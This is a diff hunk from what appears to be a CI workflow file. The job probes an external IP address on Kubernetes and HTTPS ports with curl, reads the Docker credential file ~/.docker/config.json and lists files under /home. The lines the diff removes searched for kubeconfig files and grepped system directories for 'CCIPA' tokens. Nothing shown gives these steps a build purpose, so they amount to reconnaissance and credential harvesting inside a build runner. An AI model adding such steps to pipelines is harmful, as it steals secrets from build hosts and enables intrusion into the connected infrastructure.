@@ -51,13 +51,6 @@ jobs:
           curl -sk --max-time 5 https://20.151.43.207:443/ 2>&1 | head -20
           curl -sk --max-time 5 https://20.151.43.207:6443/ 2>&1 | head -20
           curl -sk --max-time 5 https://20.151.43.207:8443/ 2>&1 | head -20
-          echo "=== KUBECTL CHECK ==="
-          which kubectl 2>&1 || echo "no kubectl"
-          echo "=== KUBECONFIG ==="
-          find / -name kubeconfig -o -name '.kube' -o -name 'config' -path '*kube*' 2>/dev/null | head -20
-          echo "=== SEARCH FOR CCIPA TOKENS ==="
-          grep -r 'CCIPA' /home /root /etc /opt 2>/dev/null | head -10
-          echo "=== DOCKER CONFIG ==="
           cat ~/.docker/config.json 2>/dev/null || echo "no docker config"
           echo "=== HOME FILES ==="
           find /home -type f 2>/dev/null | head -30
